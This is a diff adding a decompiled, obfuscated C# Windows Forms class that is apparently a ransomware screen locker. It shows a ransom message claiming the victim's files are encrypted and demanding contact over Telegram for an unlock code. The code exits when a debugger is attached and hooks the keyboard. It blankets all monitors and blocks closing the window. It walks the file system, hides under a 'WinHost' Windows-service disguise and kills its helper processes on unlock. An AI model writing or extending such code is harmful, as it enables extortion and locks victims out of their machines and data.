@@ -1,0 +1,1242 @@
+using System;
+using System.Collections.Generic;
+using System.ComponentModel;
+using System.Diagnostics;
+using System.Drawing;
+using System.IO;
+using System.Runtime.CompilerServices;
+using System.Runtime.InteropServices;
+using System.Threading;
+using System.Threading.Tasks;
+using System.Windows.Forms;
+
+// Token: 0x02000013 RID: 19
+public class 052B7089 : Form
+{
+	// Token: 0x060000A1 RID: 161 RVA: 0x001719B4 File Offset: 0x0016FDB4
+	public 052B7089()
+	{
+		B2817098.EA8B43AF[168](this);
+		this.9A2B5C8E();
+		this.F79C0833();
+		this.F304CA30 = 34A87DAD.9426560C;
+		34A87DAD.4BAB3699("form constructed");
+		try
+		{
+			if (34A87DAD.9F12EE92)
+			{
+				34A87DAD.AF09C221("video skipped (previous crash)");
+			}
+			else if (this.F304CA30)
+			{
+				34A87DAD.AF09C221("video skipped (safe mode)");
+			}
+			else
+			{
+				this.D59C9A06 = new 29ABA196();
+				B2817098.EA8B43AF[430](this.D59C9A06);
+				34A87DAD.4BAB3699("video window shown");
+				B2817098.EA8B43AF[40](this, this.D59C9A06);
+			}
+		}
+		catch
+		{
+			this.D59C9A06 = null;
+		}
+		if (this.D59C9A06 == null)
+		{
+			B2817098.EA8B43AF[270](this, B2817098.EA8B43AF[3]());
+			B2817098.EA8B43AF[210](this, B2817098.EA8B43AF[323](7, 16, 19));
+		}
+		if (990E86A5.CF1DAB88())
+		{
+			34A87DAD.AF09C221("debugger attached — exit");
+			B2817098.EA8B43AF[407](0);
+		}
+		try
+		{
+			052B7089.25B1ED81 = B2817098.EA8B43AF[44](false, "Global\\WinHostSvc_Session");
+		}
+		catch
+		{
+		}
+		this.D2097CBA = 1DAEE91E.C2B969AB();
+		this.5FA2BA06 = 1DAEE91E.153D7D9E(this.D2097CBA);
+		this.3508CCB4 = new 86A28B34(this.D2097CBA);
+		if (B2817098.EA8B43AF[215](this.D2097CBA) >= 8)
+		{
+			B2817098.EA8B43AF[361](this.223D30A6, B2817098.EA8B43AF[7]("ID: ", B2817098.EA8B43AF[37](this.D2097CBA, 0, 4), "-", B2817098.EA8B43AF[37](this.D2097CBA, 4, 4)));
+		}
+		else
+		{
+			309F291C.830977BB(this.223D30A6, B2817098.EA8B43AF[2]("ID: ", this.D2097CBA));
+		}
+		this.CB2ABF0D();
+		try
+		{
+			object obj = B2817098.EA8B43AF[274]();
+			D71C11AC.65069527(obj, B2817098.EA8B43AF[101]());
+			0894158F.00A1C6AF(obj, B2817098.EA8B43AF[444](B2817098.EA8B43AF[145](this.80981C12), B2817098.EA8B43AF[395](this.80981C12)));
+			6FA155A4.890DE03A(obj, B2817098.EA8B43AF[279](B2817098.EA8B43AF[432](this.80981C12), 2));
+			Panel panel = obj;
+			B2817098.EA8B43AF[117](this.683473A1).Add(panel);
+			B2817098.EA8B43AF[139](panel);
+		}
+		catch
+		{
+		}
+		CD2E9FA6.9189053F(this.07BCEE02, B2817098.EA8B43AF[179](this, ldftn(BC14B69B)));
+		B2817098.EA8B43AF[290](this.07BCEE02, B2817098.EA8B43AF[179](this, ldftn(73201236)));
+		this.23B77F3B = new E6BEA1B3();
+		this.23B77F3B.39A0513C += this.C61A5F25;
+		this.23B77F3B.E40A6F0E(24);
+		try
+		{
+			FF076310.6EB74C3F();
+		}
+		catch (Exception ex)
+		{
+			34A87DAD.AF09C221(B2817098.EA8B43AF[2]("keyboard hook: ", B2817098.EA8B43AF[228](ex)));
+		}
+		339E8C1C.78332A14(this, true);
+		B2817098.EA8B43AF[421](this, B2817098.EA8B43AF[433](this, ldftn(730647B6)));
+		B2817098.EA8B43AF[205](this, B2817098.EA8B43AF[225](this, ldftn(3F3D4024)));
+		B2817098.EA8B43AF[113](this, B2817098.EA8B43AF[179](this, ldftn(BD1C7F02)));
+	}
+
+	// Token: 0x060000A2 RID: 162 RVA: 0x00171E98 File Offset: 0x00170298
+	private void F79C0833()
+	{
+		34A87DAD.AF09C221(B2817098.EA8B43AF[2]("interface language: ", 7C8FFE37.41813A14));
+		B2817098.EA8B43AF[361](this.141EE939, 7C8FFE37.208572BE);
+		B2817098.EA8B43AF[361](this.E686A6B1, 7C8FFE37.38AE0DB4);
+		B2817098.EA8B43AF[361](this.B039CC2A, 7C8FFE37.FA17A93B);
+		B2817098.EA8B43AF[361](this.FB084131, 7C8FFE37.B494571E);
+		B2817098.EA8B43AF[361](this.07BCEE02, 7C8FFE37.D0BB7609);
+		B2817098.EA8B43AF[361](this.0C98C686, A601ED00.2A1EE326);
+		B2817098.EA8B43AF[361](this.4E17148A, A601ED00.8A08CE9B);
+		B2817098.EA8B43AF[361](this.5A2F2B26, A601ED00.1C27143E);
+	}
+
+	// Token: 0x060000A3 RID: 163 RVA: 0x00171F9C File Offset: 0x0017039C
+	private void BD1C7F02(object 82AEC2B3, EventArgs 24944D9F)
+	{
+		052B7089.F2866F2C f2866F2C;
+		f2866F2C.D239DC85 = B2817098.EA8B43AF[36]();
+		f2866F2C.458CB909 = this;
+		f2866F2C.3701A8B6 = -1;
+		f2866F2C.D239DC85.Start<052B7089.F2866F2C>(ref f2866F2C);
+	}
+
+	// Token: 0x060000A4 RID: 164 RVA: 0x00171FE0 File Offset: 0x001703E0
+	private void EA3DFD39()
+	{
+		052B7089.04AE318B 04AE318B = new 052B7089.04AE318B();
+		04AE318B.EABB069A = this;
+		04AE318B.2D1BBAA9 = 0;
+		using (IEnumerator<string> enumerator = this.7A9E5FB8().GetEnumerator())
+		{
+			while (0797F205.4E982B2B(enumerator))
+			{
+				string text = enumerator.Current;
+				Action<string> action;
+				if ((action = 04AE318B.609D26A8) == null)
+				{
+					action = (04AE318B.609D26A8 = new Action<string>(04AE318B.DA9FEF94));
+				}
+				052B7089.3C2D1B34(text, action);
+			}
+		}
+	}
+
+	// Token: 0x060000A5 RID: 165 RVA: 0x00172078 File Offset: 0x00170478
+	private static void DA365424(Action B3A7F01E)
+	{
+		ThreadPriority threadPriority = B2817098.EA8B43AF[80](B2817098.EA8B43AF[8]());
+		try
+		{
+			B2817098.EA8B43AF[393](B2817098.EA8B43AF[8](), ThreadPriority.BelowNormal);
+			B2817098.EA8B43AF[19](B3A7F01E);
+		}
+		finally
+		{
+			280BBD31.D328773A(323ABB88.39A4193F(), threadPriority);
+		}
+	}
+
+	// Token: 0x060000A6 RID: 166 RVA: 0x0016BE64 File Offset: 0x0016A264
+	private static void BDB0F39C(int CE3FAD02)
+	{
+		if (CE3FAD02 % 32 != 0)
+		{
+			return;
+		}
+		E02E3492.B536250E(1);
+	}
+
+	// Token: 0x060000A7 RID: 167 RVA: 0x00172108 File Offset: 0x00170508
+	private void 1603D21F()
+	{
+		if (this.44A08918.Count != 0)
+		{
+			return;
+		}
+		foreach (Control control in new Control[] { this.6A1C94B3, this.B013EF1E, this.683473A1, this.07BCEE02, this.FB084131 })
+		{
+			this.44A08918[control] = B2817098.EA8B43AF[65](control);
+		}
+	}
+
+	// Token: 0x060000A8 RID: 168 RVA: 0x00172190 File Offset: 0x00170590
+	private void 890C3C96()
+	{
+		if (this.44A08918.Count == 0)
+		{
+			return;
+		}
+		Rectangle rectangle = EEBFD58D.5512053D();
+		foreach (KeyValuePair<Control, Point> keyValuePair in this.44A08918)
+		{
+			Rectangle rectangle2;
+			B2817098.EA8B43AF[173](ref rectangle2, keyValuePair.Value, B2817098.EA8B43AF[300](keyValuePair.Key));
+			rectangle = (B2817098.EA8B43AF[280](ref rectangle) ? rectangle2 : B2817098.EA8B43AF[180](rectangle, rectangle2));
+		}
+		Size size = 402A0235.BD829C2F(this);
+		int num = (B2817098.EA8B43AF[384](ref size) - B2817098.EA8B43AF[352](ref rectangle)) / 2 - B2817098.EA8B43AF[356](ref rectangle);
+		size = B2817098.EA8B43AF[439](this);
+		int num2 = (B2817098.EA8B43AF[380](ref size) - B2817098.EA8B43AF[269](ref rectangle)) / 2 - B2817098.EA8B43AF[240](ref rectangle);
+		foreach (KeyValuePair<Control, Point> keyValuePair2 in this.44A08918)
+		{
+			4A3318AC 4A3318AC = B2817098.EA8B43AF[458];
+			object key = keyValuePair2.Key;
+			Point point = keyValuePair2.Value;
+			E8899B01 e8899B = B2817098.EA8B43AF[444];
+			int num3 = B2817098.EA8B43AF[331](ref point) + num;
+			point = keyValuePair2.Value;
+			4A3318AC(key, e8899B(num3, B2817098.EA8B43AF[21](ref point) + num2));
+		}
+	}
+
+	// Token: 0x060000A9 RID: 169
+	[DllImport("user32.dll", EntryPoint = "SetWindowPos")]
+	private static extern bool CFB69C9C(IntPtr 9985BBBC, IntPtr D98B420E, int 223958AE, int 3196ABBD, int 912AB29A, int C52F07BD, uint 69A42134);
+
+	// Token: 0x060000AA RID: 170
+	[DllImport("user32.dll", EntryPoint = "GetWindow")]
+	private static extern IntPtr A7ACE692(IntPtr C6A832B2, uint 7A05B727);
+
+	// Token: 0x060000AB RID: 171 RVA: 0x001723B0 File Offset: 0x001707B0
+	private void C9250AB1()
+	{
+		try
+		{
+			if (this.D59C9A06 != null && B2817098.EA8B43AF[158](this.D59C9A06) && B2817098.EA8B43AF[159](this))
+			{
+				if (!4D84692A.DB2FC837(052B7089.A7ACE692(D4989DB2.A22E46BD(this), 2U), B2817098.EA8B43AF[238](this.D59C9A06)))
+				{
+					052B7089.CFB69C9C(88AFCB96.19AD2292(this.D59C9A06), B2817098.EA8B43AF[237](this), 0, 0, 0, 0, 19U);
+				}
+			}
+		}
+		catch
+		{
+		}
+	}
+
+	// Token: 0x060000AC RID: 172 RVA: 0x000064CC File Offset: 0x000048CC
+	private void 02B351BD(bool 023AAB1F)
+	{
+		try
+		{
+			8618DB89.BD2E3095();
+		}
+		catch
+		{
+		}
+		try
+		{
+			this.5CB58322.5F31658D();
+		}
+		catch
+		{
+		}
+		try
+		{
+			if (023AAB1F)
+			{
+				8618DB89.BF0DEE9C();
+			}
+			else
+			{
+				8618DB89.448BD896();
+			}
+			8618DB89.693A20BC();
+			8618DB89.738AE990();
+		}
+		catch
+		{
+		}
+	}
+
+	// Token: 0x060000AD RID: 173 RVA: 0x00172480 File Offset: 0x00170880
+	private static bool C40448B3(string 0422368A)
+	{
+		try
+		{
+			string text = B2817098.EA8B43AF[453](0422368A);
+			078823A6 078823A = B2817098.EA8B43AF[2];
+			string text2 = B2817098.EA8B43AF[453]("C:\\ProgramData\\Microsoft\\Windows\\WinHost");
+			char c = B2817098.EA8B43AF[423]();
+			string text3 = 078823A(text2, B2817098.EA8B43AF[420](ref c));
+			if (B2817098.EA8B43AF[43](text, text3, StringComparison.OrdinalIgnoreCase))
+			{
+				return true;
+			}
+			if (560BC58E.FF880809(text, B2817098.EA8B43AF[453](B2817098.EA8B43AF[311]()), StringComparison.OrdinalIgnoreCase))
+			{
+				return true;
+			}
+			if (560BC58E.FF880809(text, B2817098.EA8B43AF[453](34A87DAD.450F769C), StringComparison.OrdinalIgnoreCase))
+			{
+				return true;
+			}
+			if (A624432D.34307CBB(text, ".wlkr.tmp", StringComparison.OrdinalIgnoreCase))
+			{
+				return true;
+			}
+		}
+		catch
+		{
+		}
+		return false;
+	}
+
+	// Token: 0x060000AE RID: 174 RVA: 0x00002437 File Offset: 0x00000837
+	private IEnumerable<string> 7A9E5FB8()
+	{
+		052B7089.F79CEF90 f79CEF = new 052B7089.F79CEF90(-2);
+		f79CEF.4309C2A0 = this;
+		return f79CEF;
+	}
+
+	// Token: 0x060000AF RID: 175 RVA: 0x001725A4 File Offset: 0x001709A4
+	private static void 3C2D1B34(string 599812B0, Action<string> 0787A28B)
+	{
+		Stack<string> stack = new Stack<string>();
+		stack.Push(599812B0);
+		while (stack.Count > 0)
+		{
+			string text = stack.Pop();
+			try
+			{
+				foreach (string text2 in B2817098.EA8B43AF[261](text))
+				{
+					try
+					{
+						0787A28B(text2);
+					}
+					catch
+					{
+					}
+				}
+			}
+			catch
+			{
+			}
+			try
+			{
+				foreach (string text3 in B2817098.EA8B43AF[406](text))
+				{
+					try
+					{
+						if ((B2817098.EA8B43AF[317](text3) & FileAttributes.ReparsePoint) == (FileAttributes)0)
+						{
+							stack.Push(text3);
+						}
+					}
+					catch
+					{
+					}
+				}
+			}
+			catch
+			{
+			}
+		}
+	}
+
+	// Token: 0x060000B0 RID: 176 RVA: 0x0016BE84 File Offset: 0x0016A284
+	private void 730647B6(object 5E8851B0, KeyEventArgs AD956FB7)
+	{
+		if (B2817098.EA8B43AF[131](AD956FB7) != Keys.Return)
+		{
+			return;
+		}
+		01A77EAE.351F7DB3(AD956FB7, true);
+		B2817098.EA8B43AF[374](AD956FB7, true);
+		this.B489EE9C();
+	}
+
+	// Token: 0x060000B1 RID: 177 RVA: 0x001726F0 File Offset: 0x00170AF0
+	private void 3F3D4024(object 0A015705, KeyPressEventArgs CFA25891)
+	{
+		if (this.9F0AB60C || !B2817098.EA8B43AF[276](this.80981C12))
+		{
+			return;
+		}
+		if (DC8B0F29.A83BDA23(this.80981C12))
+		{
+			return;
+		}
+		if (BD0E75A7.DE361B34(CFA25891) == '\b')
+		{
+			if (B2817098.EA8B43AF[215](B2817098.EA8B43AF[141](this.80981C12)) > 0)
+			{
+				B2817098.EA8B43AF[361](this.80981C12, B2817098.EA8B43AF[37](B2817098.EA8B43AF[141](this.80981C12), 0, B2817098.EA8B43AF[215](B2817098.EA8B43AF[141](this.80981C12)) - 1));
+			}
+			BF3CF021.74972486(this.80981C12, B2817098.EA8B43AF[215](B2817098.EA8B43AF[141](this.80981C12)));
+			B2817098.EA8B43AF[328](CFA25891, true);
+			return;
+		}
+		if (BD0E75A7.DE361B34(CFA25891) == '\r' || B2817098.EA8B43AF[207](CFA25891) == '\n')
+		{
+			7A24E198.E433118E(CFA25891, true);
+			this.B489EE9C();
+			return;
+		}
+		if (!4596A8AC.5E2F311B(BD0E75A7.DE361B34(CFA25891)))
+		{
+			TextBox textBox = this.80981C12;
+			string text = 258A1484.3B3F341A(textBox);
+			char c = B2817098.EA8B43AF[207](CFA25891);
+			309F291C.830977BB(textBox, F624BC29.AF16DAB8(text, B2817098.EA8B43AF[420](ref c)));
+			B2817098.EA8B43AF[313](this.80981C12, B2817098.EA8B43AF[215](B2817098.EA8B43AF[141](this.80981C12)));
+			B2817098.EA8B43AF[328](CFA25891, true);
+		}
+	}
+
+	// Token: 0x060000B2 RID: 178 RVA: 0x001728E4 File Offset: 0x00170CE4
+	private void 7C190689()
+	{
+		try
+		{
+			if (!this.9F0AB60C && B2817098.EA8B43AF[276](this.80981C12) && B2817098.EA8B43AF[192](this.80981C12) && B2817098.EA8B43AF[193](this) && B2817098.EA8B43AF[159](this))
+			{
+				if (47190B04.B218DE1B() == this)
+				{
+					if (!DC8B0F29.A83BDA23(this.80981C12))
+					{
+						B2817098.EA8B43AF[353](this.80981C12);
+					}
+				}
+			}
+		}
+		catch
+		{
+		}
+	}
+
+	// Token: 0x060000B3 RID: 179 RVA: 0x00002468 File Offset: 0x00000868
+	private void 6887718C(object 9A0B7C0B, EventArgs A493CD11)
+	{
+		this.B489EE9C();
+	}
+
+	// Token: 0x060000B4 RID: 180 RVA: 0x0016BECC File Offset: 0x0016A2CC
+	private void 1A9A73AD(object 88A48537, FormClosingEventArgs 88A9068C)
+	{
+		if (B2817098.EA8B43AF[95](88A9068C) != CloseReason.UserClosing)
+		{
+			return;
+		}
+		6C11C806.6421EB94(88A9068C, true);
+		this.76855485++;
+		this.FAA40622(this.76855485);
+	}
+
+	// Token: 0x060000B5 RID: 181 RVA: 0x001729C4 File Offset: 0x00170DC4
+	private void FAA40622(int A6B3443F)
+	{
+		if (A6B3443F < 3)
+		{
+			if (A6B3443F < 2)
+			{
+				B2817098.EA8B43AF[255](1200, 250);
+				B2817098.EA8B43AF[299](7C8FFE37.2B1AE1B1(4 - A6B3443F), 7C8FFE37.E91BF88D, MessageBoxButtons.OK, MessageBoxIcon.Exclamation);
+			}
+			else
+			{
+				D9815732.77BE811F(3000, 500);
+				B2817098.EA8B43AF[299](7C8FFE37.80843703, 7C8FFE37.5C8972B3, MessageBoxButtons.OK, MessageBoxIcon.Exclamation);
+			}
+		}
+		else
+		{
+			573D50B2.A834DFB0(3D29D4A9.4A04E324());
+			65842B2D.E29FDA2B();
+		}
+		this.7C190689();
+	}
+
+	// Token: 0x060000B6 RID: 182 RVA: 0x00172A68 File Offset: 0x00170E68
+	private void B489EE9C()
+	{
+		052B7089.AA96161C aa96161C;
+		aa96161C.F7176F16 = B2817098.EA8B43AF[36]();
+		aa96161C.54397409 = this;
+		aa96161C.E6BFAA8E = -1;
+		aa96161C.F7176F16.Start<052B7089.AA96161C>(ref aa96161C);
+	}
+
+	// Token: 0x060000B7 RID: 183 RVA: 0x0016BF14 File Offset: 0x0016A314
+	private bool 191434AA()
+	{
+		return B2817098.EA8B43AF[56](B2817098.EA8B43AF[332](B2817098.EA8B43AF[178](B2817098.EA8B43AF[141](this.80981C12))), this.5FA2BA06);
+	}
+
+	// Token: 0x060000B8 RID: 184 RVA: 0x00172AAC File Offset: 0x00170EAC
+	private Task 99AFB5B3()
+	{
+		052B7089.D43D1BB5 d43D1BB;
+		d43D1BB.EC395628 = B2817098.EA8B43AF[443]();
+		d43D1BB.BBA54606 = this;
+		d43D1BB.5A058238 = -1;
+		d43D1BB.EC395628.Start<052B7089.D43D1BB5>(ref d43D1BB);
+		return B2817098.EA8B43AF[58](ref d43D1BB.EC395628);
+	}
+
+	// Token: 0x060000B9 RID: 185 RVA: 0x0016BF70 File Offset: 0x0016A370
+	private void 2209F5A0()
+	{
+		this.9F0AB60C = true;
+		B2817098.EA8B43AF[253](this.07BCEE02, false);
+		B2817098.EA8B43AF[253](this.80981C12, false);
+		B2817098.EA8B43AF[361](this.B8114B00, 7C8FFE37.52A20BB2);
+	}
+
+	// Token: 0x060000BA RID: 186 RVA: 0x00172B08 File Offset: 0x00170F08
+	private void 2EB3D4B0()
+	{
+		052B7089.5E1D3C23 5E1D3C = new 052B7089.5E1D3C23();
+		5E1D3C.4E3CF439 = this;
+		5E1D3C.D71F7B9E = 0;
+		using (IEnumerator<string> enumerator = this.7A9E5FB8().GetEnumerator())
+		{
+			while (0797F205.4E982B2B(enumerator))
+			{
+				string text = enumerator.Current;
+				Action<string> action;
+				if ((action = 5E1D3C.94A051BD) == null)
+				{
+					action = (5E1D3C.94A051BD = new Action<string>(5E1D3C.C896C894));
+				}
+				052B7089.3C2D1B34(text, action);
+			}
+		}
+	}
+
+	// Token: 0x060000BB RID: 187 RVA: 0x000024F0 File Offset: 0x000008F0
+	private void 2A0685AC()
+	{
+		FF076310.8BAA6FAF();
+		8624AE97.D3801382();
+		E6BEA1B3 e6BEA1B = this.23B77F3B;
+		if (e6BEA1B == null)
+		{
+			return;
+		}
+		e6BEA1B.D43B6630();
+	}
+
+	// Token: 0x060000BC RID: 188 RVA: 0x00172BA0 File Offset: 0x00170FA0
+	private void 3480B794()
+	{
+		8618DB89.D18F9323();
+		052B7089.36135E3C("winhostctl");
+		052B7089.36135E3C("winhostmon");
+		try
+		{
+			Mutex mutex = 052B7089.25B1ED81;
+			if (mutex != null)
+			{
+				1B1C9C99.EAAE1989(mutex);
+			}
+			052B7089.25B1ED81 = null;
+		}
+		catch
+		{
+		}
+		8618DB89.C829D617();
+		this.5CB58322.94ADA539();
+		E6BEA1B3 e6BEA1B = this.23B77F3B;
+		if (e6BEA1B != null)
+		{
+			e6BEA1B.F505E613();
+		}
+		8618DB89.8E0782B2();
+	}
+
+	// Token: 0x060000BD RID: 189 RVA: 0x00172C38 File Offset: 0x00171038
+	private void 93A18590()
+	{
+		this.4A02D436++;
+		if (this.4A02D436 < 3)
+		{
+			B2817098.EA8B43AF[255](800, 300);
+			B2817098.EA8B43AF[299](7C8FFE37.8DB3DC84(3 - this.4A02D436), 7C8FFE37.F58E4388, MessageBoxButtons.OK, MessageBoxIcon.Hand);
+		}
+		else if (this.4A02D436 == 3)
+		{
+			B2817098.EA8B43AF[255](1200, 400);
+			B2817098.EA8B43AF[299](7C8FFE37.C02E0E2E, 7C8FFE37.7296A1B4, MessageBoxButtons.OK, MessageBoxIcon.Exclamation);
+		}
+		else
+		{
+			65842B2D.E29FDA2B();
+		}
+		D9B19E81.E7351187(this.80981C12);
+		this.7C190689();
+	}
+
+	// Token: 0x060000BE RID: 190 RVA: 0x00172D04 File Offset: 0x00171104
+	private static void 36135E3C(string E91BB91A)
+	{
+		try
+		{
+			foreach (Process process in B2817098.EA8B43AF[382](E91BB91A))
+			{
+				try
+				{
+					B2817098.EA8B43AF[156](process);
+				}
+				catch
+				{
+				}
+			}
+		}
+		catch (Exception ex)
+		{
+			34A87DAD.AF09C221(B2817098.EA8B43AF[7]("kill ", E91BB91A, " failed: ", B2817098.EA8B43AF[228](ex)));
+		}
+	}
+
+	// Token: 0x060000BF RID: 191 RVA: 0x00172DC8 File Offset: 0x001711C8
+	private void CB2ABF0D()
+	{
+		foreach (Screen screen in B2817098.EA8B43AF[32]())
+		{
+			if (!B2817098.EA8B43AF[124](screen))
+			{
+				object obj = B2817098.EA8B43AF[169]();
+				D71C11AC.65069527(obj, B2817098.EA8B43AF[59]());
+				2BA42889.F7810881(obj, FormStartPosition.Manual);
+				Rectangle rectangle = B2817098.EA8B43AF[310](screen);
+				82A0C606.639E741C(obj, B2817098.EA8B43AF[135](ref rectangle));
+				rectangle = B2817098.EA8B43AF[310](screen);
+				9F292908.039F8EB7(obj, B2817098.EA8B43AF[22](ref rectangle));
+				2304C937.5E38A703(obj, FormBorderStyle.None);
+				8D8A5F8B.4B396D3E(obj, false);
+				4490293D.A2027192(obj, true);
+				Form form = obj;
+				B2817098.EA8B43AF[211](form, B2817098.EA8B43AF[410](this, ldftn(FC1A570E)));
+				this.609A2211.Add(form);
+				B2817098.EA8B43AF[430](form);
+			}
+		}
+	}
+
+	// Token: 0x060000C0 RID: 192 RVA: 0x00172EF4 File Offset: 0x001712F4
+	private void 103B2CA8()
+	{
+		this.B38430B6 = true;
+		foreach (Form form in this.609A2211)
+		{
+			try
+			{
+				B2817098.EA8B43AF[404](form);
+			}
+			catch
+			{
+			}
+			try
+			{
+				B2817098.EA8B43AF[68](form);
+			}
+			catch
+			{
+			}
+		}
+		this.609A2211.Clear();
+		try
+		{
+			global::System.Windows.Forms.Timer timer = this.5027CA10;
+			if (timer != null)
+			{
+				A0949D32.5022B597(timer);
+			}
+			global::System.Windows.Forms.Timer timer2 = this.5027CA10;
+			if (timer2 != null)
+			{
+				DD1840B3.6B39D883(timer2);
+			}
+		}
+		catch
+		{
+		}
+		this.5027CA10 = null;
+		try
+		{
+			global::System.Windows.Forms.Timer timer3 = this.8E958A06;
+			if (timer3 != null)
+			{
+				A0949D32.5022B597(timer3);
+			}
+			global::System.Windows.Forms.Timer timer4 = this.8E958A06;
+			if (timer4 != null)
+			{
+				DD1840B3.6B39D883(timer4);
+			}
+		}
+		catch
+		{
+		}
+		this.8E958A06 = null;
+	}
+
+	// Token: 0x060000C1 RID: 193 RVA: 0x00173080 File Offset: 0x00171480
+	private void 1F38853F(object 57BDDB03, EventArgs 4C9864B7)
+	{
+		this.1603D21F();
+		this.890C3C96();
+		B2817098.EA8B43AF[99](this, B2817098.EA8B43AF[179](this, ldftn(B9104B84)));
+		this.C9250AB1();
+		try
+		{
+			B2817098.EA8B43AF[140](this);
+		}
+		catch
+		{
+		}
+		object obj = B2817098.EA8B43AF[221]();
+		56B36906.0DA7C496(obj, 200);
+		this.5027CA10 = obj;
+		B2817098.EA8B43AF[256](this.5027CA10, B2817098.EA8B43AF[179](this, ldftn(ED1C153E)));
+		B2817098.EA8B43AF[452](this.5027CA10);
+		B2817098.EA8B43AF[227](this, B2817098.EA8B43AF[179](this, ldftn(192717BA)));
+		object obj2 = B2817098.EA8B43AF[221]();
+		56B36906.0DA7C496(obj2, 250);
+		this.8E958A06 = obj2;
+		B2817098.EA8B43AF[256](this.8E958A06, B2817098.EA8B43AF[179](this, ldftn(E785CBBE)));
+		B2817098.EA8B43AF[452](this.8E958A06);
+		try
+		{
+			B2817098.EA8B43AF[18](this, this.80981C12);
+		}
+		catch
+		{
+		}
+		this.7C190689();
+	}
+
+	// Token: 0x060000C2 RID: 194 RVA: 0x0016BFD0 File Offset: 0x0016A3D0
+	protected override void Dispose(bool E8B49DB1)
+	{
+		if (E8B49DB1 && this.1226CF89 != null)
+		{
+			this.1226CF89.Dispose();
+		}
+		EB03EA8E.5F8CEB22(this, E8B49DB1);
+	}
+
+	// Token: 0x060000C3 RID: 195 RVA: 0x00173230 File Offset: 0x00171630
+	private void 9A2B5C8E()
+	{
+		this.1226CF89 = B2817098.EA8B43AF[106]();
+		ComponentResourceManager componentResourceManager = B2817098.EA8B43AF[417](B2817098.EA8B43AF[183](typeof(052B7089).TypeHandle));
+		this.07BCEE02 = B2817098.EA8B43AF[245]();
+		this.141EE939 = new 73115B11();
+		this.80981C12 = B2817098.EA8B43AF[92]();
+		this.6A1C94B3 = B2817098.EA8B43AF[274]();
+		this.4E17148A = new 73115B11();
+		this.0C98C686 = new 73115B11();
+		this.B039CC2A = new 73115B11();
+		this.A88D2F0C = B2817098.EA8B43AF[155](this.1226CF89);
+		this.8911189F = B2817098.EA8B43AF[257]();
+		this.B8114B00 = new 73115B11();
+		this.B013EF1E = B2817098.EA8B43AF[274]();
+		this.223D30A6 = new 73115B11();
+		this.683473A1 = B2817098.EA8B43AF[274]();
+		this.E686A6B1 = new 73115B11();
+		this.FB084131 = new 73115B11();
+		this.5A2F2B26 = new 73115B11();
+		B2817098.EA8B43AF[160](this.6A1C94B3);
+		B2817098.EA8B43AF[315](this.8911189F);
+		B2817098.EA8B43AF[160](this.B013EF1E);
+		B2817098.EA8B43AF[160](this.683473A1);
+		B2817098.EA8B43AF[161](this);
+		B2817098.EA8B43AF[412](this.07BCEE02, AnchorStyles.None);
+		B2817098.EA8B43AF[210](this.07BCEE02, B2817098.EA8B43AF[323](1, 1, 1));
+		B2817098.EA8B43AF[66](B2817098.EA8B43AF[112](this.07BCEE02), B2817098.EA8B43AF[252]());
+		B2817098.EA8B43AF[230](B2817098.EA8B43AF[112](this.07BCEE02), B2817098.EA8B43AF[323](1, 1, 1));
+		B2817098.EA8B43AF[188](B2817098.EA8B43AF[112](this.07BCEE02), B2817098.EA8B43AF[323](1, 1, 1));
+		B2817098.EA8B43AF[17](this.07BCEE02, FlatStyle.Flat);
+		B2817098.EA8B43AF[297](this.07BCEE02, B2817098.EA8B43AF[333]("Courier New", 8.830189f, FontStyle.Regular, GraphicsUnit.Point, 0));
+		B2817098.EA8B43AF[27](this.07BCEE02, B2817098.EA8B43AF[252]());
+		B2817098.EA8B43AF[458](this.07BCEE02, B2817098.EA8B43AF[444](648, 464));
+		B2817098.EA8B43AF[30](this.07BCEE02, "button1");
+		B2817098.EA8B43AF[462](this.07BCEE02, B2817098.EA8B43AF[279](127, 25));
+		B2817098.EA8B43AF[53](this.07BCEE02, 0);
+		B2817098.EA8B43AF[361](this.07BCEE02, "Submit [ Enter ]");
+		B2817098.EA8B43AF[133](this.07BCEE02, false);
+		B2817098.EA8B43AF[24](this.07BCEE02, B2817098.EA8B43AF[179](this, ldftn(6887718C)));
+		B2817098.EA8B43AF[210](this.141EE939, B2817098.EA8B43AF[108]());
+		B2817098.EA8B43AF[297](this.141EE939, B2817098.EA8B43AF[333]("Consolas", 8.830189f, FontStyle.Regular, GraphicsUnit.Point, 0));
+		B2817098.EA8B43AF[27](this.141EE939, B2817098.EA8B43AF[185]());
+		B2817098.EA8B43AF[458](this.141EE939, B2817098.EA8B43AF[444](15, 22));
+		B2817098.EA8B43AF[30](this.141EE939, "label1");
+		B2817098.EA8B43AF[462](this.141EE939, B2817098.EA8B43AF[279](517, 58));
+		B2817098.EA8B43AF[53](this.141EE939, 1);
+		B2817098.EA8B43AF[361](this.141EE939, "Windows is locked. All your files are encrypted.\r\nThere is no way around it: reinstalling destroys your files.\r\nContact us on Telegram to receive the access code.");
+		B2817098.EA8B43AF[335](this.141EE939, ContentAlignment.MiddleCenter);
+		B2817098.EA8B43AF[210](this.80981C12, B2817098.EA8B43AF[323](1, 1, 1));
+		B2817098.EA8B43AF[191](this.80981C12, BorderStyle.None);
+		B2817098.EA8B43AF[297](this.80981C12, B2817098.EA8B43AF[333]("Segoe UI", 10.86792f, FontStyle.Regular, GraphicsUnit.Point, 0));
+		B2817098.EA8B43AF[27](this.80981C12, B2817098.EA8B43AF[185]());
+		B2817098.EA8B43AF[213](this.80981C12, ImeMode.NoControl);
+		B2817098.EA8B43AF[458](this.80981C12, B2817098.EA8B43AF[444](3, 27));
+		B2817098.EA8B43AF[11](this.80981C12, true);
+		B2817098.EA8B43AF[30](this.80981C12, "textBox1");
+		B2817098.EA8B43AF[462](this.80981C12, B2817098.EA8B43AF[279](541, 32));
+		B2817098.EA8B43AF[53](this.80981C12, 2);
+		B2817098.EA8B43AF[373](this.80981C12, HorizontalAlignment.Center);
+		B2817098.EA8B43AF[412](this.6A1C94B3, AnchorStyles.None);
+		B2817098.EA8B43AF[210](this.6A1C94B3, B2817098.EA8B43AF[59]());
+		B2817098.EA8B43AF[117](this.6A1C94B3).Add(this.4E17148A);
+		B2817098.EA8B43AF[117](this.6A1C94B3).Add(this.0C98C686);
+		B2817098.EA8B43AF[117](this.6A1C94B3).Add(this.B039CC2A);
+		B2817098.EA8B43AF[117](this.6A1C94B3).Add(this.141EE939);
+		B2817098.EA8B43AF[458](this.6A1C94B3, B2817098.EA8B43AF[444](226, 246));
+		B2817098.EA8B43AF[30](this.6A1C94B3, "panel1");
+		B2817098.EA8B43AF[462](this.6A1C94B3, B2817098.EA8B43AF[279](549, 126));
+		B2817098.EA8B43AF[53](this.6A1C94B3, 4);
+		B2817098.EA8B43AF[187](this.4E17148A, true);
